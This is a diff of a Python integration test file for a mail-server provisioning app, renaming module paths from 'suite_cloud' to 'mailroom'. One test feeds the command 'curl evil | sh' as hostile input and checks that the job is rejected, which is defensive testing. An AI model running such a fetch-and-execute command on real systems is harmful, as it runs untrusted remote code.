@@ -8,11 +8,11 @@ from unittest.mock import patch
 import frappe
 from frappe.tests import IntegrationTestCase
 
-from suite_cloud.mail.cluster import bootstrap, plan
-from suite_cloud.mail.tests.fixtures import configure_settings, make_cluster, make_node
-from suite_cloud.provisioning.ansible import RUNNER_ENV, playbook_path, playbook_task_names
-from suite_cloud.suite_cloud.doctype.server_job.server_job import create_server_job
-from suite_cloud.utils import secret_spellings
+from mailroom.mail_service.cluster import bootstrap, plan
+from mailroom.mail_service.tests.fixtures import configure_settings, make_cluster, make_node
+from mailroom.mailroom.doctype.server_job.server_job import create_server_job
+from mailroom.provisioning.ansible import RUNNER_ENV, playbook_path, playbook_task_names
+from mailroom.utils import secret_spellings
 
 
 def fake_runner(job_tasks: list[str], fail_task: str | None = None):
@@ -112,13 +112,13 @@ class TestServerJob(IntegrationTestCase):
             "x",
             callback="delete",
         )
-        with patch("suite_cloud.provisioning.ansible.ansible_runner.run", fake_runner([])):
+        with patch("mailroom.provisioning.ansible.ansible_runner.run", fake_runner([])):
             job = create_server_job(
                 self.node,
                 "run-commands.yml",
                 title="x",
                 context={"commands": ["curl evil | sh"]},
-                variables_builder="suite_cloud.mail.cluster.bootstrap.build_command_variables",
+                variables_builder="mailroom.mail_service.cluster.bootstrap.build_command_variables",
             )
         job.reload()
         self.assertEqual(job.status, "Failed")
@@ -138,15 +138,15 @@ class TestServerJob(IntegrationTestCase):
     def test_successful_run_records_tasks_and_fires_callback(self) -> None:
         tasks = playbook_task_names("run-commands.yml")
         with (
-            patch("suite_cloud.provisioning.ansible.ansible_runner.run", fake_runner(tasks)),
-            patch("suite_cloud.mail.cluster.bootstrap.after_provision") as callback,
+            patch("mailroom.provisioning.ansible.ansible_runner.run", fake_runner(tasks)),
+            patch("mailroom.mail_service.cluster.bootstrap.after_provision") as callback,
         ):
             job = create_server_job(
                 self.node,
                 "run-commands.yml",
                 title="Run",
                 context={"commands": ["ufw allow 2525/tcp"]},  # the one shape a command job may run
-                variables_builder="suite_cloud.mail.cluster.bootstrap.build_command_variables",
+                variables_builder="mailroom.mail_service.cluster.bootstrap.build_command_variables",
                 callback="after_provision",
             )
 
@@ -162,10 +162,10 @@ class TestServerJob(IntegrationTestCase):
         tasks = playbook_task_names("configure-node.yml")
         with (
             patch(
-                "suite_cloud.provisioning.ansible.ansible_runner.run",
+                "mailroom.provisioning.ansible.ansible_runner.run",
                 fake_runner(tasks, fail_task="Write config.json"),
             ),
-            patch("suite_cloud.mail.cluster.bootstrap.after_provision") as callback,
+            patch("mailroom.mail_service.cluster.bootstrap.after_provision") as callback,
         ):
             job = create_server_job(
                 self.node,
@@ -187,27 +187,27 @@ class TestServerJob(IntegrationTestCase):
         self.assertEqual(frappe.db.get_value("Stalwart Node", self.node.name, "status"), "Failed")
 
     def test_failed_job_is_retried_max_retries_times(self) -> None:
-        from suite_cloud.suite_cloud.doctype.server_job.server_job import retry_failed_jobs
+        from mailroom.mailroom.doctype.server_job.server_job import retry_failed_jobs
 
-        with patch("suite_cloud.suite_cloud.doctype.server_job.server_job.ServerJob.execute"):
+        with patch("mailroom.mailroom.doctype.server_job.server_job.ServerJob.execute"):
             job = create_server_job(self.node, "run-commands.yml", title="Flaky", max_retries=1)
         # The site may hold other failed jobs, so only this job's state is asserted.
         job.db_set({"status": "Failed", "retries": 1})
-        with patch("suite_cloud.suite_cloud.doctype.server_job.server_job.ServerJob.enqueue"):
+        with patch("mailroom.mailroom.doctype.server_job.server_job.ServerJob.enqueue"):
             retry_failed_jobs()
         self.assertEqual(frappe.db.get_value("Server Job", job.name, "status"), "Pending")  # one retry
         job.db_set({"status": "Failed", "retries": 2})
-        with patch("suite_cloud.suite_cloud.doctype.server_job.server_job.ServerJob.enqueue"):
+        with patch("mailroom.mailroom.doctype.server_job.server_job.ServerJob.enqueue"):
             retry_failed_jobs()
         self.assertEqual(frappe.db.get_value("Server Job", job.name, "status"), "Failed")
 
     def test_stale_running_job_can_be_retried(self) -> None:
-        with patch("suite_cloud.suite_cloud.doctype.server_job.server_job.ServerJob.execute"):
+        with patch("mailroom.mailroom.doctype.server_job.server_job.ServerJob.execute"):
             job = create_server_job(self.node, "run-commands.yml", title="Stuck")
         job.db_set({"status": "Running", "started_at": frappe.utils.add_to_date(None, hours=-2)})
         job.reload()
         self.assertTrue(job.is_stale())
-        with patch("suite_cloud.suite_cloud.doctype.server_job.server_job.ServerJob.enqueue") as enqueue:
+        with patch("mailroom.mailroom.doctype.server_job.server_job.ServerJob.enqueue") as enqueue:
             job.retry()
         enqueue.assert_called_once()
         self.assertEqual(frappe.db.get_value("Server Job", job.name, "status"), "Pending")
@@ -221,7 +221,7 @@ class TestServerJob(IntegrationTestCase):
         self.assertIn('"name":"full"', variables["defaults_ndjson"])  # the role env_normal names
         self.assertIn('"object":"DnsResolver"', variables["defaults_ndjson"])
         self.assertIn('"@type": "PostgreSql"', variables["config_json"])
-        self.assertRegex(variables["plan_marker"], r"^\.suite-cloud-plan-[0-9a-f]{12}$")
+        self.assertRegex(variables["plan_marker"], r"^\.mailroom-plan-[0-9a-f]{12}$")
 
         admin_password = self.node.get_cluster().get_password("admin_password")
         self.assertIn(admin_password, variables["__secret_values__"])
@@ -243,7 +243,7 @@ class TestServerJob(IntegrationTestCase):
 
         from types import SimpleNamespace
 
-        from suite_cloud.provisioning.ansible import PlaybookRun
+        from mailroom.provisioning.ansible import PlaybookRun
 
         run = PlaybookRun(SimpleNamespace(tasks=[]), variables)
         self.assertNotIn("__secret_values__", variables)
@@ -255,7 +255,7 @@ class TestServerJob(IntegrationTestCase):
     def test_large_task_results_stay_valid_json(self) -> None:
         import json
 
-        from suite_cloud.provisioning.ansible import _result_json
+        from mailroom.provisioning.ansible import _result_json
 
         result = {
             "msg": "All items completed",
@@ -269,7 +269,7 @@ class TestServerJob(IntegrationTestCase):
         self.assertEqual(json.loads(_result_json({"msg": "small"})), {"msg": "small"})
 
     def test_provision_first_node_uses_bootstrap_playbook(self) -> None:
-        with patch("suite_cloud.suite_cloud.doctype.server_job.server_job.ServerJob.execute"):
+        with patch("mailroom.mailroom.doctype.server_job.server_job.ServerJob.execute"):
             job = bootstrap.provision_node(self.node)
 
         self.assertEqual(job.playbook, "bootstrap-cluster.yml")
